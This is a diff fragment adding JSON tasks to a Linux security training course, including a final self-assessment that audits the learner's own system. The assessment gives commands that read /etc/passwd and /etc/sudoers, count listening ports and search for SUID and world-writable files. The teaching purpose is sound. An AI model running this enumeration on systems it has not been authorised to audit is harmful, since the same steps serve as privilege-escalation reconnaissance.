+        "purpose": "Source of config files to analyze",
+        "security_significance": "Recent config changes = potential issues",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "Pipelines reveal patterns single commands miss",
+      "Empty results may mean missing data (logs disabled?) - investigate",
+      "Always validate pipeline output makes sense",
+      "Document pipelines for reproducibility"
+    ],
+    "common_mistakes": [
+      "Building pipelines too complex to debug (build step by step)",
+      "Not testing each pipeline stage independently",
+      "Forgetting to pipe to head when results could be massive",
+      "Missing error redirection (`2>/dev/null`) when scanning systems"
+    ],
+    "industry_standards": [
+      "NIST 800-92: Log Management",
+      "SANS Log Analysis: Pipeline methodology",
+      "PCI-DSS 10.6: Daily log review (pipelines enable this)"
+    ],
+    "verification_command": "ls /var/log/*.log 2>/dev/null | wc -l",
+    "expected_output": "Number of log files in /var/log",
+    "hints": [
+      "Build pipelines incrementally - add one filter at a time",
+      "Test each stage: pipe to head, see if intermediate output is what you expect",
+      "Use `tee` to debug: `cmd1 | tee /tmp/stage1.txt | cmd2`"
+    ],
+    "next_steps": [
+      "Task 040: Phase 1 final consolidation",
+      "Task 041: Phase 2 - IAM begins!",
+      "Task 180: Build automated log monitoring"
+    ],
+    "difficulty": 3,
+    "time_goal_minutes": 12,
+    "exposure_type": "medium_review",
+    "prerequisites": ["foundation_019", "foundation_020", "foundation_031"],
+    "wsl_compatible": true,
+    "wsl_notes": "Log analysis fully works in WSL. Some specific logs may not exist - adapt to what's available."
+  },
+  {
+    "task_id": "foundation_040",
+    "concept_id": "foundation_review",
+    "phase": 1,
+    "domain": "Foundation",
+    "sequence_number": 40,
+    "title": "Phase 1 Final: Complete Foundation Mastery Assessment",
+    "what": "Complete Phase 1 with a comprehensive practical exam: a multi-step security assessment that uses every skill learned. This is the gateway to Phase 2.",
+    "why": "Phase 1 built your foundation. This task confirms mastery before advancing. Real interviews and jobs test exactly this kind of combined skill. Pass this, and you're ready for security-specific learning.",
+    "when": "This is your mock interview practice. This is your day-one job readiness check. Every senior security engineer can do this in their sleep. Time to join their ranks.",
+    "core_principle": "Foundation Mastery - The basics done well enable everything that follows. Strong foundation = sky's the limit.",
+    "career_relevance": {
+      "cloud_security": "Day 1 task at any cloud security job: 'audit this Linux server'. You'll do this.",
+      "security_engineer": "Standard interview practical: 'walk me through assessing this system'. You're ready.",
+      "devsecops": "First task on new pipeline: 'understand this environment'. Same skills, scaled."
+    },
+    "instruction": "Phase 1 Final Assessment - Complete System Security Profile:\n\n**System Identification:**\n1. OS and kernel: `cat /etc/os-release | grep PRETTY && uname -r`\n2. Hostname: `hostname`\n3. Uptime: `uptime`\n\n**User & Access:**\n4. Total users: `wc -l < /etc/passwd`\n5. Users with shells: `grep -E ':/bin/(bash|sh|zsh)$' /etc/passwd | wc -l`\n6. Groups defined: `wc -l < /etc/group`\n7. Sudo-capable users: `grep -E '^[^#].*ALL.*ALL' /etc/sudoers 2>/dev/null | head -5`\n\n**Process & Service:**\n8. Total processes: `ps aux | wc -l`\n9. Top CPU consumer: `ps aux --sort=-%cpu | awk 'NR==2 {print $11}'`\n10. Active services: `systemctl list-units --type=service --state=active 2>/dev/null | head -5`\n\n**Network:**\n11. Listening ports: `ss -tln | grep -c LISTEN`\n12. External IP: `ip -br addr | grep -v lo`\n\n**Security:**\n13. SUID files: `find / -perm -4000 -type f 2>/dev/null | wc -l`\n14. World-writable in /etc: `find /etc -type f -perm -002 2>/dev/null | wc -l` (should be 0!)\n15. Recent /etc changes: `find /etc -type f -mtime -7 2>/dev/null | wc -l`\n\n**Write 3-sentence summary**: What did you find? Anything concerning? Next steps?",
+    "command_hint": "cat /etc/os-release | grep PRETTY && uname -r && wc -l < /etc/passwd",
+    "filesystem_paths": [
+      {
+        "path": "/etc/",
+        "purpose": "System configuration audit target",
+        "security_significance": "Central source of security configurations",
+        "is_critical": true
+      },
+      {
+        "path": "/etc/passwd",
+        "purpose": "User account audit source",
+        "security_significance": "Authentication infrastructure",
+        "is_critical": true
+      },
+      {
+        "path": "/etc/sudoers",
+        "purpose": "Privilege escalation audit",
+        "security_significance": "Defines who has elevated privileges",
+        "is_critical": true
+      },
+      {
+        "path": "/var/log/",
+        "purpose": "Security event source",
+        "security_significance": "Where security incidents are recorded",
+        "is_critical": true
+      }
+    ],
+    "security_implications": [
+      "Outdated OS = unpatched CVEs = vulnerable",
+      "Too many users with shells = excessive attack surface",
+      "Unexpected SUID files = potential privilege escalation",
+      "World-writable in /etc = immediate critical finding",
+      "Recent /etc changes you didn't make = potential compromise"
+    ],
+    "common_mistakes": [
+      "Rushing through commands without thinking about results",
+      "Not writing the summary - communication matters!",
+      "Missing the 'so what?' interpretation",
+      "Forgetting this is what you do FOR REAL in security jobs"
+    ],
+    "industry_standards": [
+      "NIST 800-53 RA-3: Risk Assessment - this is mini-assessment",
+      "CIS Controls v8: Inventory and Control of Software Assets",
+      "Real-world: every security engineer assessment follows this pattern"
+    ],
+    "verification_command": "echo 'Phase 1 Foundation Complete! 40 tasks done.'",
+    "expected_output": "Confirmation - you're ready for Phase 2",
+    "hints": [
+      "This consolidates EVERY skill from Tasks 1-39",
+      "Take your time - this is the most important task in Phase 1",
+      "If anything feels unfamiliar, that's the topic to review",
+      "The summary at the end is the most valuable part - it's what security engineers actually deliver"
+    ],
+    "next_steps": [
+      "🎉 Phase 1 Complete! Foundation mastered.",
+      "Task 041: Phase 2 begins - Identity & Access Control",
+      "Phase 2 builds: user/group deep dive, sudo, SSH, PAM, capabilities",
+      "Phase 3 (Network Security) will build on Phase 1+2",
+      "Final goal: Ready for graduate scheme by Phase 7"
+    ],
+    "difficulty": 4,
+    "time_goal_minutes": 20,
+    "exposure_type": "long_review",
+    "prerequisites": ["foundation_030", "foundation_036", "foundation_037", "foundation_038", "foundation_039"],
+    "wsl_compatible": true,
+    "wsl_notes": "Full assessment works in WSL2. Some findings will differ from real servers (less services, different SUID set) - the methodology and results interpretation are what matter for your career."
+  }
+]
